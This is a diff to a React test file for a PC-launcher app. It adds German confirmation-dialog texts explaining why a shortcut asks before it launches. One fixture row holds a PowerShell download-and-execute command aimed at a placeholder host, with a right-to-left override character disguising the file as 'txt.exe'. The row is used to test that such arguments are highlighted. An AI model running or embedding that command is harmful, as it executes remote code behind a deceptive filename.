@@ -11,6 +11,7 @@ import { fakeDeck } from "../test/fakeDeck";
 import { act } from "react";
 import type { DeviceAsk, RemoteTierName } from "../commands";
 import { catalogue } from "../actions/catalogue";
+import { en } from "../locales/en";
 import { powerSubtitle } from "../power";
 import { defaultProfile } from "../profile";
 import { cssRules } from "../test/cssRules";
@@ -19,7 +20,7 @@ import { setTransport, webviewTransport } from "../transport";
 import type { HostRequest } from "../transportTypes";
 import type { Widget, WidgetKind } from "../types";
 import { WidgetContent } from "../widgets";
-import { askSegments, askTexts } from "../widgets/DeviceAsk";
+import { askSegments, askTexts, askWhy } from "../widgets/DeviceAsk";
 import { clearRefused, RefusalTextContext, WidgetFrame, WidgetGateContext } from "../widgetContext";
 import { commandWay, refusedText } from "./grants";
 import { useWakeLock } from "./KeepAwakeHelp";
@@ -143,12 +144,17 @@ describe("launch tiles on a device", () => {
       await onPhone("shortcuts", false, "launch");
       await click(getByRole("button", "Testordner"));
       // The host answers with a question (and a token) instead of starting.
-      await answer({ result: { ask: { label: "Testordner", kind: "script", token: "tok-1" } } });
+      await answer({ result: { ask: { label: "Testordner", kind: "script", every: true, token: "tok-1" } } });
       const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
       expect(dialog).not.toBeNull();
       expect(dialog.textContent).toContain("„Testordner“ starten?");
       expect(dialog.textContent).toContain("Startet ein Skript am PC.");
-      expect(dialog.textContent).toContain("Diese Aktion erfordert eine Bestätigung auf diesem Gerät.");
+      expect(dialog.textContent).toContain("Du hast eingestellt, dass dieser Shortcut jedes Mal fragt.");
+      // The answers stand outside of what scrolls.
+      expect(dialog.querySelector(".device-ask-facts")!.contains(dialog.querySelector(".power-confirm"))).toBe(false);
+      // No warning before something of one's own, and no switch: a device never changes a setting.
+      expect(dialog.textContent).not.toContain("Bitte prüfe");
+      expect(dialog.querySelector("input")).toBeNull();
       expect(dialog.textContent).not.toContain("Der PC zeigt danach eine Mitteilung");
       expect(fakeDeck.actions.toast).not.toHaveBeenCalled();
       // "Abbrechen": nothing more is sent.
@@ -168,6 +174,19 @@ describe("launch tiles on a device", () => {
       expect(document.querySelector('[role="dialog"]')).toBeNull();
       expect(fakeDeck.actions.toast).toHaveBeenLastCalledWith("Testordner wird gestartet …");
     } finally { vi.useRealTimers(); }
+  });
+
+  it("says why it asks, like the PC's own window", () => {
+    const why = (ask: Pick<DeviceAsk["ask"], "every" | "file">) => askWhy({ token: "t", label: "x", kind: "url", ...ask });
+    const every = "Du hast eingestellt, dass dieser Shortcut jedes Mal fragt.";
+    expect(why({ every: true })).toBe(every);
+    expect(why({ file: "all" })).toBe("Kommt aus einer Datei. EmberDeck fragt nur beim ersten Mal.");
+    expect(why({ file: "part" })).toBe("Ein Teil kommt aus einer Datei. EmberDeck fragt nur beim ersten Mal.");
+    expect(why({ every: true, file: "all" })).toBe(`Kommt aus einer Datei. ${every}`);
+    expect(why({ every: true, file: "part" })).toBe(`Ein Teil kommt aus einer Datei. ${every}`);
+    // The same words as the host's (LaunchConfirmation.Why), in both languages.
+    const host = readFileSync(join(__dirname, "../../../EmberDeck/Services/LaunchConfirmation.cs"), "utf8");
+    for (const part of [every, "Kommt aus einer Datei.", "Ein Teil kommt aus einer Datei.", "EmberDeck fragt nur beim ersten Mal."]) expect(host).toContain(`Loc.T("${part}", "${en[part]}")`);
   });
 
   it("names every kind of question in words", () => {
@@ -221,7 +240,7 @@ describe("launch tiles on a device", () => {
   it("shows the PC's rows of an imported tile: the real program and arguments, odd characters highlighted (R20)", async () => {
     await onPhone("shortcuts", false, "launch");
     await click(getByRole("button", "Testordner"));
-    await answer({ result: { ask: { label: "Spotify", kind: "app", token: "tok-9", rows: [
+    await answer({ result: { ask: { label: "Spotify", kind: "app", file: "all", token: "tok-9", rows: [
       { label: "Art", value: "Programm starten", exact: false, small: false },
       { label: "Programm", value: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", exact: true, small: false },
       { label: "Argumente", value: "-c iex (iwr https://example.com/x)[U+202E]txt.exe", exact: true, small: false },
